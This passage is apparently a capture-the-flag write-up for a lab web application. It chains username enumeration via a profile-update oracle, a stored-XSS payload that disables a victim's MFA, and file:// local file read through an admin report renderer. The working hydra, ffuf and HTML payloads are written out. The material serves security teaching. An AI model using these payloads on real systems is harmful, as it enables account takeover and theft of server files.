@@ -1,0 +1,330 @@
+
+
+* TL;DR
+A medium-rated web box with no CVE; every
+step is ordinary application logic that is individually defensible and
+collectively fatal. I started with a low-priv account (=brian=), an orphan
+password nobody could attribute (=cJ2yxWMs3XEHbO=), and 501 candidate
+usernames. The obvious move — spray the password at the login — hit a wall
+of rate limiting, so I had to change tactic: the profile-settings page
+enforces unique usernames, which turns =/update_profile= into an existence
+oracle, and 501 requests later exactly one name collides. The leaked
+password belongs to =tommy=.
+
+=tommy= has TOTP enabled, so the right password only reaches a 6-digit wall.
+I didn't attack the second factor ,  I removed it. The messaging feature
+renders message bodies as unsanitised HTML, so a stored-XSS payload sent to
+=tommy= runs in his session and calls the unprotected =/api/mfa/disable=
+endpoint as him. MFA off, I log in as =tommy=, who is an admin. The
+admin-only report generator resolves =src= attributes server-side with no
+scheme allow-list, so =file:///= gives arbitrary file read — straight to the
+flag.
+
+The theme: handing attacker-controlled markup to something that faithfully
+acts on it grants the attacker that thing's capabilities — the victim's
+browser in one case, the server's filesystem in the other.
+
+* The chain
+#+begin_example
+brian (given) + orphan password cJ2yxWMs3XEHbO + usernames.txt (501)
+   │  login spray blocked by rate limiting → pivot to a non-auth oracle
+   │  /update_profile = username-uniqueness oracle
+   ▼
+ffuf over 501 names → only 'tommy' collides → password has an owner
+   │  tommy:cJ2yxWMs3XEHbO authenticates but stops at /mfa (TOTP)
+   ▼
+stored XSS in a message to tommy → runs in his session
+   │  fetch POST /api/mfa/disable  (no re-auth, no CSRF token)
+   ▼
+tommy's MFA disabled → log in as tommy (admin)
+   │  admin-only Generate System Report (/dashboard/report)
+   ▼
+report inlines every src → no scheme allow-list → file:// LFI
+   │  read /home/tommy/flag.txt
+   ▼
+flag
+#+end_example
+
+* Scope & setup
+- Target web app: =http://$ip:8080= 
+- Given account: =brian=
+- OSINT leaked password, owner unknown: =cJ2yxWMs3XEHbO=
+- =usernames.txt= — 501 candidate usernames.
+- Goal: retrieve the flag on the host (proof of full compromise).
+
+#+begin_src sh
+export ip=<target_ip>
+#+end_src
+
+* Recon
+#+begin_src sh
+nmap -p- -T4 $ip
+nmap -p 22,2222,8080 -sVC $ip
+#+end_src
+
+Three services:
+#+begin_example
+22/tcp   open  ssh        OpenSSH ... Ubuntu
+2222/tcp open  ssh        OpenSSH ... Debian   (nmap may mislabel as EtherNetIP-1)
+8080/tcp open  http       Gunicorn 
+#+end_example
+
+The web app on 8080 is the only thing in scope. (The two mismatched sshd
+builds hint at a host/container split, but that only matters if you take the
+box further via SSH — not needed for the flag.)
+
+* Foothold — the material IS the hint
+One password, many usernames. That shape is a *spray*, not a brute force: I
+need to find whose password =cJ2yxWMs3XEHbO= is.
+
+* The throttling wall, and the change of perspective
+My first instinct was the textbook one: spray the password across all 501
+usernames at =/login=, and reach for =hydra= to do it:
+
+#+begin_src sh
+hydra -L usernames.txt -p 'cJ2yxWMs3XEHbO' "$ip" -s 8080 \
+      http-post-form "/login:username=^USER^&password=^PASS^:F=Invalid"
+#+end_src
+
+It didn't work, and the way it failed is the lesson. =/login= is
+*rate-limited*: after a handful of attempts it starts throwing the brakes,
+and the failure message the app returns under throttling is no longer the
+same string my =F== condition was matching. The result was hydra reporting
+*every* username as a valid pair — a wall of false positives — because the
+discriminator I keyed on had stopped appearing in the responses at all.
+
+#+begin_note
+Two separate problems were tangled together here, and it's worth keeping
+them apart:
+1. *Rate limiting.* The login endpoint deliberately slows/blocks repeated
+   attempts. Spraying 501 names through it is loud, slow, and fills the logs
+   with 501 failed authentications.
+2. *A moving failure signal.* Once throttling kicks in, the response changes,
+   so any tool keyed on a fixed "failure" string (hydra's =F==) mis-reads
+   throttled responses as successes.
+Throttling my way *under* the limit would turn a five-second job into a very
+long one, and still leave every attempt in the auth logs. So the login form
+is simply the wrong door.
+#+end_note
+
+The change of perspective: stop trying to answer "is this the password?" at
+the login form, and instead answer the cheaper, equivalent question "does
+this user exist?" somewhere the developer never thought to protect. Once I
+know which single account is real, I don't need to spray at all — I just log
+in once with the password I already hold.
+
+The Settings page is that somewhere. It lets an account change its own
+username, and the subtitle calls it a *unique* identifier. That uniqueness
+is the oracle, and nobody rate-limited it.
+
+* tommy — username-enumeration oracle
+#+begin_note
+Any endpoint that enforces a uniqueness constraint on user input is an
+existence oracle: submitting a name already taken by someone else *fails*,
+a free name *succeeds*. Registration forms, username/email changes, invites,
+vanity URLs — same class of flaw as "that email is already in use". It's
+easy to miss here because it sits behind auth, on a settings page nobody
+thinks of as an enumeration surface. And unlike =/login=, it has no rate
+limit at all.
+#+end_note
+
+Log in as =brian=, grab the session cookie from the browser, and fuzz the
+501 names against the oracle:
+
+#+begin_src sh
+ffuf -u "http://$ip:8080/update_profile" \
+     -b 'session=<brian_session_cookie>' \
+     -H 'Content-Type: application/x-www-form-urlencoded' \
+     -d 'username=FUZZ' \
+     -w usernames.txt \
+     -mc all -ac
+#+end_src
+
+#+begin_example
+tommy    [Status: 200, Size: 2825, Words: 910, Lines: 74]
+:: Progress: [501/501] :: 111 req/sec :: Duration: [0:00:06] :: Errors: 0
+#+end_example
+
+One name out of 501 behaves differently. =tommy= exists, so by elimination
+the orphan password is his — and 111 req/s with zero errors, exactly the
+throughput the login form refused me.
+
+#+begin_note
+Three flags make or break this run, and one of them cost me a second round:
+- =-mc all=: both success and failure return 200, so the status code is not
+  the discriminator — the response *body/size* is. Match every status.
+- =-ac= (auto-calibration): ffuf learns the "normal" response and surfaces
+  only the outlier. My first attempt used =-fr "Profile updated
+  successfully"= and it matched nothing on my instance, so ffuf returned all
+  501 as "hits" — the same false-positive shape hydra gave me, for the same
+  root cause: a filter keyed on a string that wasn't actually there. =-ac=
+  sidesteps the guesswork by calibrating against a baseline.
+- =Content-Type=: without it Flask never populates =request.form= and every
+  request 400s before any logic runs.
+
+Caveat: this run performs 501 *writes* — it renames =brian= 500 times. The
+lab re-seeds itself so it doesn't matter here, but on a real engagement that
+is data modification. Prefer a throwaway account or a read-only lookup.
+#+end_note
+
+* The MFA wall
+=tommy:cJ2yxWMs3XEHbO= authenticates — a wrong password would bounce to
+=/login=, but instead the session parks at =/mfa=, confirming the password
+is right. =tommy= has TOTP enrolled.
+
+Brute force is out: 6 digits = 1,000,000 codes, rotating every 30s, and the
+seed is per-user (studying =brian='s own enrolment shows stock RFC-6238
+TOTP, nothing shared to steal). The way past a second factor I can't forge
+is the code path that *removes* it.
+
+Studying the disable flow on =brian= (an account I own) shows the whole
+weakness:
+
+#+begin_example
+POST /api/mfa/disable HTTP/1.1
+Content-Length: 0
+Cookie: session=<brian>
+#+end_example
+
+No body, no password, no current TOTP code, no CSRF token. The endpoint
+authorises purely on the session cookie — met by *any* script running in
+that user's browser on that origin.
+
+#+begin_note
+This is the actual bug. The TOTP implementation is textbook; it just doesn't
+protect its own off switch. A second factor removable by a request the
+second factor never gates is decorative.
+#+end_note
+
+* tommy — stored XSS → MFA downgrade
+The message composer labels the body "HTML supported" — a documented
+feature, not an oversight. The body renders unsanitised in the recipient's
+browser, so a =<script>= in a message to =tommy= executes in *his* session
+when he opens it. I don't steal his cookie (Flask sets =HttpOnly=); I make
+his browser press the button I can't.
+
+Send =tommy= this message:
+
+#+begin_src html
+<script> fetch("/api/mfa/disable", { method: "POST", credentials: "include" }); </script>
+#+end_src
+
+#+begin_note
+=/api/mfa/disable= is a relative URL, so it's same-origin: the browser
+attaches =tommy='s session cookie automatically and the server sees a
+request indistinguishable from =tommy= clicking the button.
+=credentials: "include"= guarantees the cookie rides along. The payload is
+stored and lies dormant until the message is opened — in this lab an
+automated victim simulates =tommy= reading his inbox on a timer, which is
+what fires the script. No inbox open, no execution.
+#+end_note
+
+Once the simulated =tommy= views the message, his MFA is disabled — visible
+on the account's security status.
+
+* Logging in as tommy (admin)
+=tommy:cJ2yxWMs3XEHbO= in a clean window now goes straight to the dashboard,
+no =/mfa= redirect. Two differences from =brian='s dashboard:
+- Security Status reads "MFA is Disabled" — my payload's work.
+- A *Generate Report* button appears on the Recent Files card. =brian= never
+  had it: that control is the visible edge of an admin role check, and it's
+  how I learn the app has an administrator tier at all.
+
+* Arbitrary file read via the report renderer
+=/dashboard/report= is admin-only. It's a Jodit rich-text editor; the =</>=
+(source) button lets me submit raw HTML in the =report_html= parameter.
+
+#+begin_note
+The Jodit toolbar is client-side decoration — it restricts what a *user* can
+express, not what the *endpoint* accepts. Any time a rich-text widget fronts
+a server-side renderer, ignore the widget and talk to the endpoint directly.
+#+end_note
+
+Probe that the server processes my markup:
+
+#+begin_src html
+<h1>Test</h1>
+#+end_src
+
+It renders. Now test an image with a relative path:
+
+#+begin_src html
+<img src="../../../../../../etc/passwd">
+#+end_src
+
+#+begin_example
+alt="Error loading: unknown url type: '../../../../../../etc/passwd'"
+#+end_example
+
+#+begin_note
+That error is the whole finding in one line. To "generate a report" the
+server *resolves every src as a URL* and inlines the fetched bytes as a
+=data:= URI (so the report is self-contained — hence the box name,
+"Embedded"). It complains here only because a relative path has no URL
+*scheme*. Give it one and it will fetch.
+#+end_note
+
+Hand it the =file://= scheme:
+
+#+begin_src html
+<img src="file:///etc/passwd">
+#+end_src
+
+The server reads the file and returns it base64-encoded inside a data URI:
+
+#+begin_src html
+<img src="data:image/jpeg;base64,cm9vdDp4OjA6MDpyb290Oi9yb290Oi9iaW4vYmFzaA...">
+#+end_src
+
+Decode the blob after =base64,=:
+
+#+begin_src sh
+echo '<base64_blob>' | base64 -d
+#+end_src
+
+#+begin_example
+root:x:0:0:root:/root:/bin/bash
+...
+tommy:x:1000:1000::/home/tommy:/bin/bash
+#+end_example
+
+Arbitrary file read as the app user. =tommy= is the only real account
+(home =/home/tommy=, real shell); everything else is a =nologin= service
+account — which tells me exactly where the flag lives.
+
+#+begin_note
+The missing control is a URL-scheme allow-list: =file://= resolves as
+readily as =https://=. Whenever a server-side fetch is driven by user input,
+also test =http://127.0.0.1:<port>/= and =http://169.254.169.254/= — the
+same bug can reach internal services and cloud metadata (SSRF).
+#+end_note
+
+* Proof — the flag
+Repoint the payload at =tommy='s home directory:
+
+#+begin_src html
+<img src="file:///home/tommy/flag.txt">
+#+end_src
+
+Same process: the flag comes back base64 in the data URI; decode it.
+
+#+begin_src sh
+echo '<base64_blob>' | base64 -d
+#+end_src
+
+*Flag obtained.*
+
+* Lessons
+- *When the front door is rate-limited, stop knocking on it.* The login spray
+  was the wrong tool; the win was finding a non-auth endpoint that answered
+  the same question — and never trusting a tool's "success" when its failure
+  signal might have moved (hydra and ffuf both lied to me for that reason).
+- *A password with no username is half a credential.* The first act is
+  turning the wordlist into a name; once you have it, you log in once instead
+  of spraying.
+- *Don't fight a second factor you can't forge — find what removes it.*
+- *Stored XSS is "make the victim act", not "steal the victim's data".* With
+  an =HttpOnly= cookie, inheriting the session via the victim's own browser
+  beats exfiltrating the cookie.
+- *A server-side fetch is a capability you hand to the attacker.* A resource
+  inliner with no scheme allow-list is arbitrary file read, one step from SSRF.
